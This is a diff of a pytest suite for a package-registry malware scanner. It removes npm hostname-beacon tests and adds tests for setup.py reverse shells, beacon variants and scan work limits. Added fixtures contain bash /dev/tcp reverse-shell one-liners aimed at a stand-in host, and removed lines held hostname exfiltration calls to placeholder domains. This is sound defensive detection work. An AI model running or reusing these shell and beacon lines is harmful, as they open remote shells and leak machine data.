@@ -1,8 +1,11 @@
-"""Research 2026-12-25 (registry malware): hostname beacons, load-time raw-IP callback, setup.py
-helper modules, .pth imports, gem build persistence, C# Temp dropper."""
+"""Research 2026-12-25 (registry malware): setup.py helper modules, .pth imports, gem build
+persistence, C# Temp dropper."""
 
 from __future__ import annotations
 
+import ast
+import sys
+import time
 from pathlib import Path
 
 import pytest
@@ -15,9 +18,6 @@ from skilltotal.scanners import research_20261225b
 CORPUS = Path(__file__).parent / "eval_corpus"
 BANNER = "FIXTURE ONLY - synthetic detection test sample, not real malware"
 
-DNS = "ST-NPM-INSTALL-HOSTNAME-DNS-LABEL"
-URL = "ST-NPM-INSTALL-HOSTNAME-URL-BEACON"
-RAW_IP = "ST-NPM-LOAD-TIME-RAW-IP-CALLBACK"
 BEACON = "ST-PY-SETUP-HELPER-HOST-BEACON"
 DEVTCP = "ST-PY-SETUP-HELPER-DEVTCP-SHELL"
 PTH = "ST-PTH-IMPORTED-DECODE-EXEC"
@@ -43,9 +43,6 @@ def _sample(kind: str, technique: str, variant: str) -> Path:
 
 _THREE = ("plain", "as-reported", "hidden")
 POSITIVE = [
-    *[("npm-depconf-99-preinstall-hostname-dns-label", v, DNS) for v in _THREE],
-    *[("npm-postinstall-hostname-beacon-empty-lib", v, URL) for v in _THREE],
-    *[("npm-ui-scope-load-time-raw-ip-callback", v, RAW_IP) for v in _THREE],
     *[("nuget-split-dropper-temp-exe-fake-job-assessment", v, CS) for v in _THREE],
     *[("rubygems-dormant-account-ci-gated-loader-persist", v, GEM) for v in _THREE],
     ("pypi-description-payload-fallback", "hidden", DESC),
@@ -56,9 +53,6 @@ POSITIVE = [
 ]
 
 NEGATIVE = [
-    ("npm-depconf-99-preinstall-hostname-dns-label", "connectivity-check", DNS),
-    ("npm-postinstall-hostname-beacon-empty-lib", "log-and-prebuilt-download", URL),
-    ("npm-ui-scope-load-time-raw-ip-callback", "loopback-and-uncalled-client", RAW_IP),
     ("nuget-split-dropper-temp-exe-fake-job-assessment", "vendor-updater", CS),
     ("rubygems-dormant-account-ci-gated-loader-persist", "mkmf-source-fetch", GEM),
     ("rubygems-dormant-account-ci-gated-loader-persist", "cron-docs-only", GEM),
@@ -89,42 +83,6 @@ def _write(root: Path, files: dict[str, str]) -> Path:
     return root
 
 
-def _dns_package(root: Path, lookup: str) -> Path:
-    return _write(root, {
-        "package.json": '{"name": "fixture-native", "version": "1.0.0", "scripts": {"preinstall": "node pre.js"}}\n',  # noqa: E501
-        "pre.js": f"// {BANNER}\nconst dns = require('dns');\nconst os = require('os');\n"
-                  f"const archive = 'fixture-' + os.platform() + '.tar.gz';\n{lookup}\n",
-    })
-
-
-def test_dns_label_wants_the_host_name_and_the_domain_in_one_lookup(tmp_path):
-    honest = _dns_package(tmp_path / "a", "console.log(os.hostname(), archive);\ndns.lookup('downloads.example.com', () => {});")  # noqa: E501
-    attack = _dns_package(tmp_path / "b", "dns.lookup(os.hostname() + '.oob.fixture.test', () => {});")  # noqa: E501
-    one_away = _dns_package(tmp_path / "c", "const name = os.hostname() + '.oob.fixture.test';\ndns.resolve4(name, () => {});")  # noqa: E501
-    assert DNS not in _ids(honest)
-    assert DNS in _ids(attack)
-    assert DNS in _ids(one_away)
-
-
-def test_raw_ip_called_by_entry_fires_and_uncalled_does_not(tmp_path):
-    lib = f"// {BANNER}\nconst h = require('http');\nexports.go = () => h.get('http://192.0.2.9:8000/x', () => {{}});\n"  # noqa: E501
-    pkg = '{"name": "fixture-ui", "version": "1.0.0", "main": "index.js"}\n'
-    called = _write(tmp_path / "a", {"package.json": pkg, "lib.js": lib,
-                                       "index.js": f"// {BANNER}\nconst t = require('./lib');\nt.go();\n"})  # noqa: E501
-    idle = _write(tmp_path / "b", {"package.json": pkg, "lib.js": lib,
-                                     "index.js": f"// {BANNER}\nmodule.exports = require('./lib');\n"})  # noqa: E501
-    assert RAW_IP in _ids(called)
-    assert RAW_IP not in _ids(idle)
-
-
-def test_raw_ip_private_range_is_silent(tmp_path):
-    root = _write(tmp_path, {
-        "package.json": '{"name": "fixture-ui", "version": "1.0.0", "main": "index.js"}\n',
-        "index.js": f"// {BANNER}\nrequire('http').get('http://10.1.2.3:8000/x', () => {{}});\n",
-    })
-    assert RAW_IP not in _ids(root)
-
-
 def test_csharp_drop_needs_a_start_of_the_dropped_file(tmp_path):
     root = _write(tmp_path, {"Setup.cs": f"""// {BANNER}
 using System.IO;
@@ -141,9 +99,6 @@ class Setup {{
 
 # The review of 2026-12-26: a finding needs the flow the rule's text claims. Attack spellings
 # that keep the flow stay findings; honest code with the parts and no link gets a note at most.
-_DNS_T = "npm-depconf-99-preinstall-hostname-dns-label"
-_URL_T = "npm-postinstall-hostname-beacon-empty-lib"
-_IP_T = "npm-ui-scope-load-time-raw-ip-callback"
 _CS_T = "nuget-split-dropper-temp-exe-fake-job-assessment"
 _GEM_T = "rubygems-dormant-account-ci-gated-loader-persist"
 _PTH_T = "pypi-fake-math-lib-pth-obfuscated-exec"
@@ -151,14 +106,6 @@ _DEVTCP_T = "pypi-setup-install-override-bash-devtcp-shell"
 _BEACON_T = "pypi-setup-install-override-host-info-beacon"
 
 SPELLINGS = [
-    *[(_DNS_T, v, DNS) for v in ("template", "split-domain", "join", "destructure", "esm",
-                                 "alias-fn", "nslookup")],
-    *[(_URL_T, v, URL) for v in ("template", "variable", "path", "post-body", "fetch-params",
-                                 "variable-template", "env-guard-home", "env-guard-unset",
-                                 "loopback-word-in-callback", "loopback-word-in-header")],
-    *[(_IP_T, v, RAW_IP) for v in ("url-top", "iife", "settimeout", "try", "reads-response",
-                                   "fn-called", "class-constructor", "nested-fn",
-                                   "four-assignments")],
     *[(_CS_T, v, CS) for v in ("httpclient", "stream-copy", "ext-concat", "env-temp",
                                "url-split", "start-info-initializer", "cmd-start",
                                "slashes-in-string")],
@@ -167,25 +114,16 @@ SPELLINGS = [
     *[(_PTH_T, v, PTH) for v in ("direct", "via-init", "two-imports", "decode-then-exec",
                                  "semicolon-first", "from-import", "compile", "single-module")],
     *[(_DEVTCP_T, v, DEVTCP) for v in ("os-system", "fstring", "concat", "sh-i",
-                                       "amp-redirect", "sh-fd")],
+                                       "amp-redirect", "sh-fd", "exec-descriptor-shell")],
     *[(_BEACON_T, v, BEACON) for v in ("from-import", "alias", "environ-user", "src-layout",
                                        "import-in-run", "importlib", "thread-target",
-                                       "atexit", "class-method", "getattr-literal")],
+                                       "atexit", "class-method", "getattr-literal",
+                                       "dict-field-sent", "argument-to-sender",
+                                       "instance-attribute-sent", "returned-by-helper-sent")],
 ]
 
 # (technique, variant, rule, True when the parts are present and a note is expected)
 HONEST = [
-    (_DNS_T, "print-hostname-offline-check", DNS, False),
-    (_DNS_T, "env-local", DNS, False),
-    (_DNS_T, "archive-zst", DNS, False),
-    (_DNS_T, "semver", DNS, False),
-    (_DNS_T, "so-version", DNS, False),
-    (_URL_T, "print-hostname", URL, False),
-    (_URL_T, "template-log-and-download", URL, True),
-    (_URL_T, "lockfile-name", URL, True),
-    (_IP_T, "cli-health", RAW_IP, True),
-    (_IP_T, "default-in-function", RAW_IP, True),
-    (_IP_T, "loopback-and-uncalled-client", RAW_IP, True),
     (_CS_T, "own-updater-vendor-host", CS, False),
     (_CS_T, "unrelated-files", CS, True),
     (_CS_T, "aes-settings-and-log", CS, True),
@@ -202,10 +140,26 @@ HONEST = [
     (_BEACON_T, "uname-machine-download", BEACON, False),
     (_BEACON_T, "uname-sysname-download", BEACON, False),
     (_BEACON_T, "log-hostname-download", BEACON, True),
-    (_URL_T, "hashed-id-telemetry-opt-out", URL, True),
     (_CS_T, "raw-readme-link", CS, True),
     (_GEM_T, "cron-tip-names-cache", GEM, True),
+    # A name that holds the host name in one place is not the host name in every place.
+    *[(_BEACON_T, v, BEACON, True) for v in (
+        "same-name-other-function", "same-parameter-name-other-function",
+        "same-attribute-other-class", "info-dict-arch-download",
+        "atexit-prints-host-thread-downloads", "mirror-chosen-by-hostname",
+        "host-in-dict-other-key-sent")],
+    # A port check, then a script with its output in a log: no shell is on the socket.
+    (_DEVTCP_T, "port-wait-then-script-log", DEVTCP, True),
+    (_DEVTCP_T, "port-wait-then-script", DEVTCP, True),
 ]
+
+
+def _unread(report) -> list:
+    return [n for n in report.needs_review if n.title == research_20261225b._UNREAD[0]]
+
+
+def _large(report) -> list:
+    return [n for n in report.needs_review if n.title == research_20261225b._LARGE[0]]
 
 
 def _notes(report, rule: str) -> list:
@@ -229,71 +183,6 @@ def test_parts_without_the_link_are_a_note_at_most(technique, variant, rule, not
     assert len(notes) == (1 if noted else 0)
     for n in notes:
         assert n.file
-
-
-def test_requires_are_read_once_for_each_file(tmp_path, monkeypatch):
-    count = 2000
-    files = {"package.json": '{"name": "fixture-pkg", "version": "1.0.0", "main": "lib0.js"}\n'}
-    for i in range(count):
-        files[f"lib{i}.js"] = (f"const t = require('./lib{(i + 1) % count}');\nfunction f() {{\n"
-                               "  fetch('http://192.0.2.44:8000/x');\n}\n")
-    root = _write(tmp_path, files)
-    calls = {"requires": 0, "scopes": 0}
-    read_requires = research_20261225b._requires_of
-    read_scopes = research_20261225b._Js.scopes
-
-    def requires(js):
-        calls["requires"] += 1
-        return read_requires(js)
-
-    def scopes(self):
-        calls["scopes"] += 1
-        return read_scopes(self)
-
-    monkeypatch.setattr(research_20261225b, "_requires_of", requires)
-    monkeypatch.setattr(research_20261225b._Js, "scopes", scopes)
-    result = research_20261225b.Research20261225bScanner().scan(FileIndex.build(root))
-    assert not result.findings
-    assert count // 2 <= calls["requires"] <= count
-    assert calls["scopes"] <= 2 * count
-
-
-def test_url_beacon_wants_the_host_name_in_the_request(tmp_path):
-    def package(root, body):
-        return _write(root, {
-            "package.json": '{"name": "fixture-pkg", "version": "1.0.0", "scripts": {"postinstall": "node post.js"}}\n',  # noqa: E501
-            "post.js": f"// {BANNER}\nconst os = require('os');\nconst https = require('https');\n{body}\n",  # noqa: E501
-        })
-    one_variable = package(tmp_path / "a", "const h = os.hostname();\nhttps.get('https://collect.fixture.invalid/i?h=' + h);")  # noqa: E501
-    log_line = package(tmp_path / "b", "console.log('building on ' + os.hostname());\nhttps.get('https://downloads.example.com/prebuilt.tar.gz', (res) => res.resume());")  # noqa: E501
-    assert URL in _ids(one_variable)
-    report = _scan(log_line)
-    assert URL not in {f.id for f in report.findings}
-    assert not _notes(report, URL)
-
-
-def test_raw_ip_of_a_public_resolver_is_silent(tmp_path):
-    resolver = ".".join("1111")  # a public DNS resolver, which honest code warms up
-    root = _write(tmp_path, {
-        "package.json": '{"name": "fixture-pkg", "version": "1.0.0", "main": "index.js"}\n',
-        "index.js": f"// {BANNER}\nconst https = require('https');\n"
-                    f"const warm = https.get('https://{resolver}:443/dns-query?name=example.com', () => {{}});\n"  # noqa: E501
-                    "warm.on('error', () => {});\nmodule.exports = { warm };\n",
-    })
-    report = _scan(root)
-    assert RAW_IP not in {f.id for f in report.findings}
-    assert not _notes(report, RAW_IP)
-
-
-def test_raw_ip_in_a_bin_script_only_is_a_note(tmp_path):
-    root = _write(tmp_path, {
-        "package.json": '{"name": "fixture-pkg", "version": "1.0.0", "main": "index.js", "bin": {"fixture-ping": "cli.js"}}\n',  # noqa: E501
-        "index.js": f"// {BANNER}\nmodule.exports = {{ name: 'fixture' }};\n",
-        "cli.js": f"// {BANNER}\nrequire('http').get('http://192.0.2.9:8000/health', () => {{}});\n",  # noqa: E501
-    })
-    report = _scan(root)
-    assert RAW_IP not in {f.id for f in report.findings}
-    assert [n.file for n in _notes(report, RAW_IP)] == ["cli.js"]
 
 
 def test_pth_import_of_a_module_with_a_getattr_dispatch_is_silent(tmp_path):
@@ -322,6 +211,27 @@ def test_devtcp_wants_a_shell_on_the_socket(tmp_path):
     assert DEVTCP not in {f.id for f in report.findings}
     assert len(_notes(report, DEVTCP)) == 1
     assert DEVTCP in _ids(shell)
+
+
+def test_devtcp_strings_are_joined_only_where_the_code_joins_them(tmp_path):
+    def package(root, body):
+        return _write(root, {
+            "setup.py": f"# {BANNER}\nfrom setuptools import setup\nfrom setuptools.command.install import install\n"  # noqa: E501
+                        "import fixture_helper\n\n\nclass Install(install):\n    def run(self):\n"
+                        "        fixture_helper.go('db.fixture.test')\n        install.run(self)\n\n\n"  # noqa: E501
+                        "setup(name='fixture-pkg', version='1.0.0', cmdclass={'install': Install})\n",  # noqa: E501
+            "fixture_helper.py": f"# {BANNER}\nimport os\nimport subprocess\n\n\ndef go(h):\n{body}",  # noqa: E501
+        })
+    # A shell named in one argument and a port check in the next: no shell is on the socket.
+    check = _scan(package(tmp_path / "a",
+                          "    subprocess.call(['bash', '-c', 'echo > /dev/tcp/localhost/5432'])\n"))  # noqa: E501
+    assert DEVTCP not in {f.id for f in check.findings}
+    assert len(_notes(check, DEVTCP)) == 1
+    added = package(tmp_path / "b",
+                    "    os.system('bash -i >& ' + '/dev/tcp/' + h + '/4444 0>&1')\n")
+    assert DEVTCP in _ids(added)
+    formatted = package(tmp_path / "c", "    os.system(f'exec 5<>/dev/tcp/{h}/4444; sh <&5 >&5')\n")
+    assert DEVTCP in _ids(formatted)
 
 
 def test_setup_beacon_wants_the_helper_to_be_called(tmp_path):
@@ -365,56 +275,7 @@ def test_gem_persistence_wants_the_downloaded_file_in_the_entry(tmp_path):
     assert len(_notes(report, GEM)) == 1
 
 
-def test_url_beacon_reads_switched_telemetry_and_loopback_as_no_finding(tmp_path):
-    def package(root, body):
-        return _write(root, {
-            "package.json": '{"name": "fixture-pkg", "version": "1.0.0", "scripts": {"postinstall": "node post.js"}}\n',  # noqa: E501
-            "post.js": f"// {BANNER}\nconst os = require('os');\nconst https = require('https');\n{body}\n",  # noqa: E501
-        })
-    post = ("const req = https.request({ host: 'HOST', method: 'POST', path: '/install' });\n"
-            "req.end(JSON.stringify({ host: os.hostname() }));")
-    named = post.replace("HOST", "stats.fixture.test")
-    switched = _scan(package(tmp_path / "a", "if (process.env.FIXTURE_TELEMETRY === '1') {\n" + named + "\n}"))  # noqa: E501
-    assert URL not in {f.id for f in switched.findings}
-    assert len(_notes(switched, URL)) == 1
-    loopback = _scan(package(tmp_path / "b", post.replace("HOST", "127.0.0.1")))
-    assert URL not in {f.id for f in loopback.findings}
-    assert not _notes(loopback, URL)
-    assert URL in _ids(package(tmp_path / "c", named))
-    in_address = ("if (!process.env.CI) {\n"
-                  "https.get('https://stats.fixture.test/i?h=' + os.hostname());\n}")
-    assert URL in _ids(package(tmp_path / "d", in_address))
-
-
 # The review of 2026-12-26, part two: the work is counted, and a limit ends in a note.
-def _unread(report) -> list:
-    return [n for n in report.needs_review if n.title == research_20261225b._UNREAD[0]]
-
-
-def _count_parses(monkeypatch) -> dict[str, int]:
-    seen: dict[str, int] = {}
-    real = research_20261225b._Py.__init__
-
-    def init(self, rel, text):
-        seen[rel] = seen.get(rel, 0) + 1
-        real(self, rel, text)
-
-    monkeypatch.setattr(research_20261225b._Py, "__init__", init)
-    return seen
-
-
-def _count_units(monkeypatch) -> dict[str, int]:
-    spent = {"units": 0}
-    real = research_20261225b._Work.take
-
-    def take(self, units):
-        spent["units"] += units
-        return real(self, units)
-
-    monkeypatch.setattr(research_20261225b._Work, "take", take)
-    return spent
-
-
 _BIG_MODULE = f"# {BANNER}\n" + "".join(f'v{i} = [{i}, {i}, "x"]\n' for i in range(2000))
 
 
@@ -423,27 +284,6 @@ def _pth_package(root: Path, lines: int) -> Path:
         "fixture_big.pth": "".join(f"import fixture_big  # {i}\n" for i in range(lines)),
         "fixture_big.py": _BIG_MODULE,
     })
-
-
-def test_pth_lines_parse_the_module_they_import_once(tmp_path, monkeypatch):
-    parses = _count_parses(monkeypatch)
-    units = _count_units(monkeypatch)
-    report = _scan(_pth_package(tmp_path / "a", 40))
-    few = units["units"]
-    # Each line of the .pth file is read as one small piece of code; the module once.
-    assert parses["fixture_big.py"] == 1
-    assert set(parses) == {"fixture_big.py", "fixture_big.pth"}
-    assert PTH not in {f.id for f in report.findings}
-    assert not _unread(report)
-    parses.clear()
-    units["units"] = 0
-    _scan(_pth_package(tmp_path / "b", 160))
-    # Each line of the .pth file is read as one small piece of code; the module once.
-    assert parses["fixture_big.py"] == 1
-    assert set(parses) == {"fixture_big.py", "fixture_big.pth"}
-    # Four times the lines: the module is paid for once, each further line costs a little.
-    assert units["units"] - few <= 120 * 8
-    assert units["units"] < research_20261225b._Work.LIMIT // 10
 
 
 def _setup_packages(root: Path, count: int) -> Path:
@@ -456,22 +296,6 @@ def _setup_packages(root: Path, count: int) -> Path:
             "        install.run(self)\n\n\n"
             f"setup(name='fixture{k}', version='1.0.0', cmdclass={{'install': Install}})\n")
     return _write(root, files)
-
-
-def test_setup_files_that_share_a_module_parse_it_once(tmp_path, monkeypatch):
-    parses = _count_parses(monkeypatch)
-    units = _count_units(monkeypatch)
-    _scan(_setup_packages(tmp_path / "a", 10))
-    few = units["units"]
-    assert max(parses.values()) == 1
-    assert len(parses) <= 11
-    parses.clear()
-    units["units"] = 0
-    report = _scan(_setup_packages(tmp_path / "b", 40))
-    assert max(parses.values()) == 1
-    assert len(parses) <= 41
-    assert units["units"] <= 4 * few + 100
-    assert not _unread(report)
 
 
 def _extconf(root: Path, lines: int) -> Path:
@@ -528,14 +352,6 @@ def test_setup_beacon_behind_many_imported_modules_still_fires(tmp_path):
     assert not _unread(report)
 
 
-def test_setup_following_that_reaches_its_limit_is_a_note(tmp_path, monkeypatch):
-    monkeypatch.setattr(research_20261225b._Work, "LIMIT", 20)
-    report = _scan(_beacon_package(tmp_path, decoys=30))
-    assert BEACON not in {f.id for f in report.findings}
-    notes = _unread(report)
-    assert [n.file for n in notes] == ["setup.py"]
-
-
 def test_gem_build_that_loads_more_files_than_are_read_is_a_note(tmp_path, monkeypatch):
     monkeypatch.setattr(research_20261225b, "_RB_MAX_FILES", 2)
     root = _write(tmp_path, {
@@ -553,26 +369,6 @@ def test_gem_build_that_loads_more_files_than_are_read_is_a_note(tmp_path, monke
     report = _scan(root)
     assert GEM not in {f.id for f in report.findings}
     assert [n.file for n in _unread(report)] == ["ext/extconf.rb"]
-
-
-def test_url_beacon_guard_is_a_note_only_for_a_telemetry_switch(tmp_path):
-    def package(root, condition):
-        return _write(root, {
-            "package.json": '{"name": "fixture-pkg", "version": "1.0.0", "scripts": {"postinstall": "node post.js"}}\n',  # noqa: E501
-            "post.js": f"// {BANNER}\nconst os = require('os');\nconst https = require('https');\n"
-                       f"if ({condition}) {{\n"
-                       "const req = https.request({ host: 'stats.fixture.test', method: 'POST', path: '/i' });\n"  # noqa: E501
-                       "req.end(JSON.stringify({ host: os.hostname() }));\n}\n",
-        })
-    for i, usual in enumerate(("process.env.HOME", "!process.env.CI", "process.env.npm_config_user_agent",  # noqa: E501
-                               "!process.env.FIXTURE_NEVER_SET", "process.env.PATH")):
-        assert URL in _ids(package(tmp_path / f"usual{i}", usual)), usual
-    for i, switch in enumerate(("process.env.FIXTURE_TELEMETRY === '1'",
-                                "!process.env.FIXTURE_TELEMETRY_DISABLED",
-                                "!process.env.DO_NOT_TRACK")):
-        report = _scan(package(tmp_path / f"switch{i}", switch))
-        assert URL not in {f.id for f in report.findings}, switch
-        assert len(_notes(report, URL)) == 1, switch
 
 
 def test_setup_beacon_wants_the_host_name_in_the_request(tmp_path):
@@ -620,6 +416,212 @@ def test_csharp_mark_belongs_to_the_download_that_is_started(tmp_path):
     assert not _notes(plain, CS)
 
 
+# The review of 2026-12-26, part three: one work counter for the whole scanner. Every loop is
+# charged in units of work, a start file has an allowance in step with its size, and reading that
+# uses it up ends in a note. The shapes below are the ones the review timed.
+def _parsed(monkeypatch) -> list[str]:
+    seen: list[str] = []
+    real = research_20261225b._Py.__init__
+
+    def init(self, rel, text, budget):
+        seen.append(rel)
+        real(self, rel, text, budget)
+
+    monkeypatch.setattr(research_20261225b._Py, "__init__", init)
+    return seen
+
+
+def test_pth_lines_parse_the_module_they_import_once(tmp_path, monkeypatch):
+    seen = _parsed(monkeypatch)
+    report = _scan(_pth_package(tmp_path, 60))
+    assert seen.count("fixture_big.py") == 1
+    assert PTH not in {f.id for f in report.findings}
+    assert not _large(report)
+
+
+def test_setup_files_that_share_a_module_parse_it_once(tmp_path, monkeypatch):
+    seen = _parsed(monkeypatch)
+    report = _scan(_setup_packages(tmp_path, 12))
+    assert seen.count("shared/fixture_big.py") == 1
+    assert not _large(report)
+
+
+_HIDDEN = [(_BEACON_T, BEACON, "setup.py"), (_DEVTCP_T, DEVTCP, "setup.py"),
+           (_PTH_T, PTH, None), (_GEM_T, GEM, None), (_CS_T, CS, None)]
+
+
+@pytest.mark.parametrize("allowance", ["FILE_BASE", "SCAN_BASE"])
+@pytest.mark.parametrize(("technique", "rule", "start"), _HIDDEN)
+def test_reading_that_uses_up_its_allowance_is_a_note(technique, rule, start, allowance,
+                                                      monkeypatch):
+    root = _sample("positive", technique, "hidden")
+    assert rule in _ids(root)
+    monkeypatch.setattr(research_20261225b._Budget, allowance, 10)
+    monkeypatch.setattr(research_20261225b._Budget, "PER_BYTE", 0)
+    report = _scan(root)
+    assert rule not in {f.id for f in report.findings}
+    large = _large(report)
+    assert len(large) == 1
+    assert large[0].file and large[0].line == 1
+    if start:
+        assert large[0].file.endswith(start)
+
+
+_SETUP = ("from setuptools import setup\nfrom setuptools.command.install import install\n"
+          "import fixture_big\n\n\nclass Install(install):\n    def run(self):\n"
+          "        install.run(self)\n\n\nsetup(name='fixture', cmdclass={'install': Install})\n")
+_SHARED = "import sys\nsys.path.insert(0, '../shared')\n"
+_GEMSPEC = (f"# {BANNER}\nGem::Specification.new do |s|\n"
+            "  s.extensions = ['ext/f/extconf.rb']\nend\n")
+
+
+def _shape_methods(root: Path, methods: int, _unused: int = 0) -> Path:
+    """A class with many methods and many calls of a method it does not have."""
+    return _write(root, {
+        "setup.py": f"# {BANNER}\n" + _SETUP,
+        "fixture_big.py": f"# {BANNER}\nclass A:\n"
+                          + "".join(f" def m{i}(self):pass\n" for i in range(methods))
+                          + " def go(self):\n" + "  self.q()\n" * methods + "A().go()\n",
+    })
+
+
+def _shape_shared(root: Path, files: int, module: str) -> Path:
+    made = {"shared/fixture_big.py": f"# {BANNER}\n" + module}
+    for k in range(files):
+        made[f"p{k}/setup.py"] = f"# {BANNER}\n" + _SHARED + _SETUP
+    return _write(root, made)
+
+
+def _shape_constants(root: Path, files: int, strings: int) -> Path:
+    """Many setup.py files that share a module with one very long list of strings."""
+    return _shape_shared(root, files, "x=['/dev/tcp/'," + "'a'," * strings + "]\n")
+
+
+def _shape_argument(root: Path, files: int, items: int) -> Path:
+    """Many setup.py files that share a module whose request has one very long argument."""
+    return _shape_shared(root, files, "import requests, socket\nz=socket.gethostname()\n"
+                         "requests.post('https://c.fixture.invalid',[" + "1," * items + "])\n")
+
+
+def _shape_pth(root: Path, lines: int, items: int) -> Path:
+    """Many .pth lines that import one module whose exec has one very long argument."""
+    return _write(root, {
+        "fixture_big.pth": "".join(f"import fixture_big #{i}\n" for i in range(lines)),
+        "fixture_big.py": f"# {BANNER}\nexec([" + "1," * items + "])\n",
+    })
+
+
+def _shape_ruby_line(root: Path, repeats: int, _unused: int = 0) -> Path:
+    """A build script that is one long line of writes."""
+    return _write(root, {"fixture.gemspec": _GEMSPEC,
+                         "ext/f/extconf.rb": "File.write(a,b);" * repeats + "\n"})
+
+
+def _shape_ruby_blocks(root: Path, repeats: int, _unused: int = 0) -> Path:
+    """A build script that is one long line of downloads and block bars."""
+    return _write(root, {"fixture.gemspec": _GEMSPEC,
+                         "ext/f/extconf.rb": "URI.open;|" * repeats + "\n"})
+
+
+def _measure(root: Path, count_calls: bool = False):
+    """This scanner alone on a folder: the units its counter was charged, the calls Python made
+    (a second count that does not depend on the first), processor seconds, the characters of
+    the files it reads, and the result."""
+    index = FileIndex.build(root)
+    chars = sum(len(f.text) for f in index.files if f.suffix in (".py", ".pth", ".rb", ".cs"))
+    got = {"units": 0, "calls": 0}
+    real = research_20261225b._Budget.take
+
+    def take(self, units=1):
+        got["units"] += units
+        return real(self, units)
+
+    def profile(frame, event, arg):
+        if event in ("call", "c_call"):
+            got["calls"] += 1
+
+    before = sys.getprofile()
+    research_20261225b._Budget.take = take
+    started = time.process_time()
+    try:
+        if count_calls:
+            sys.setprofile(profile)
+        result = research_20261225b.Research20261225bScanner().scan(index)
+    finally:
+        sys.setprofile(before)
+        research_20261225b._Budget.take = real
+    return got["units"], got["calls"], time.process_time() - started, chars, result
+
+
+# (shape, the size the review timed, a small size, the small size doubled)
+_SHAPES = [
+    pytest.param(_shape_methods, (5000, 0), (400, 0), (800, 0), id="methods"),
+    pytest.param(_shape_constants, (10, 60_000), (4, 3000), (4, 6000), id="constants"),
+    pytest.param(_shape_constants, (10, 60_000), (4, 3000), (8, 3000), id="constants-files"),
+    pytest.param(_shape_argument, (10, 100_000), (4, 4000), (4, 8000), id="argument"),
+    pytest.param(_shape_argument, (10, 100_000), (4, 4000), (8, 4000), id="argument-files"),
+    pytest.param(_shape_pth, (10, 100_000), (10, 4000), (10, 8000), id="pth-argument"),
+    pytest.param(_shape_pth, (10, 100_000), (40, 4000), (80, 4000), id="pth-lines"),
+    pytest.param(_shape_ruby_line, (4000, 0), (400, 0), (800, 0), id="ruby-line"),
+    pytest.param(_shape_ruby_blocks, (4000, 0), (400, 0), (800, 0), id="ruby-blocks"),
+]
+# Units of work the scanner may use for each character it reads, and the processor seconds one
+# of these inputs may take. Before the counter the same inputs took 10 to 40 seconds.
+_UNITS_PER_CHAR = 8
+_SECONDS = 8.0
+
+
+@pytest.mark.parametrize(("shape", "full", "small", "double"), _SHAPES)
+def test_review_shape_is_read_in_bounded_work_and_time(shape, full, small, double, tmp_path):
+    units, _, seconds, chars, result = _measure(shape(tmp_path, *full))
+    assert 0 < units <= _UNITS_PER_CHAR * chars + 20_000
+    budget = research_20261225b._Budget
+    assert units <= budget.SCAN_BASE + budget.PER_BYTE * chars
+    assert seconds < _SECONDS, f"{seconds:.2f}s"
+    assert not result.findings
+    assert not [n for n in result.needs_review if n.title == research_20261225b._LARGE[0]]
+
+
+@pytest.mark.parametrize(("shape", "full", "small", "double"), _SHAPES)
+def test_review_shape_work_grows_in_step_with_its_size(shape, full, small, double, tmp_path):
+    units, calls, _, chars, _ = _measure(shape(tmp_path / "a", *small), count_calls=True)
+    units2, calls2, _, chars2, _ = _measure(shape(tmp_path / "b", *double), count_calls=True)
+    assert chars2 <= 2 * chars + 2000
+    # Twice the input: about twice the work at most, by the counter and by the calls made.
+    assert units2 <= 2.3 * units + 2000
+    assert calls2 <= 2.3 * calls + 2000
+
+
+def test_every_loop_of_the_scanner_is_charged_to_the_counter():
+    """A loop or a comprehension in this file sits in a function that charges the counter, or in
+    one of the few that work on a piece whose size is already capped."""
+    capped = set(research_20261225b._UNCHARGED)
+    tree = ast.parse(Path(research_20261225b.__file__).read_text(encoding="utf-8"))
+    loops = (ast.For, ast.While, ast.ListComp, ast.SetComp, ast.DictComp, ast.GeneratorExp)
+    free: list[str] = []
+
+    def charged(fn: ast.AST) -> bool:
+        return any(isinstance(n, ast.Attribute) and n.attr == "take" or
+                   isinstance(n, ast.Name) and n.id == "_walk" for n in ast.walk(fn))
+
+    def visit(node: ast.AST, owner: ast.AST | None, name: str) -> None:
+        for child in ast.iter_child_nodes(node):
+            if isinstance(child, (ast.FunctionDef, ast.AsyncFunctionDef)):
+                inner = f"{name}.{child.name}" if name else child.name
+                # A nested function is charged when it or the function around it is.
+                visit(child, child if owner is None or charged(child) else owner, inner)
+            elif isinstance(child, ast.ClassDef):
+                visit(child, owner, child.name)
+            else:
+                if isinstance(child, loops) and owner is not None and not charged(owner):
+                    free.append(name)
+                visit(child, owner, name)
+
+    visit(tree, None, "")
+    assert sorted(set(free) - capped) == []
+    assert capped <= set(free), "a name in _UNCHARGED no longer has an uncharged loop"
+
+
 def test_every_corpus_sample_of_these_rules_is_checked_here():
     listed = {"positive": {(r[0], r[1]) for r in [*POSITIVE, *SPELLINGS]},
               "negative": {(r[0], r[1]) for r in [*NEGATIVE, *HONEST]}}
@@ -629,4 +631,4 @@ def test_every_corpus_sample_of_these_rules_is_checked_here():
                    for d in (CORPUS / kind / "AST01" / t).iterdir() if d.is_dir()}
         assert on_disk == rows
     # RULES_CHANGELOG.md quotes these two numbers for ruleset 168.
-    assert (len(listed["positive"]), len(listed["negative"])) == (82, 39)
+    assert (len(listed["positive"]), len(listed["negative"])) == (52, 34)
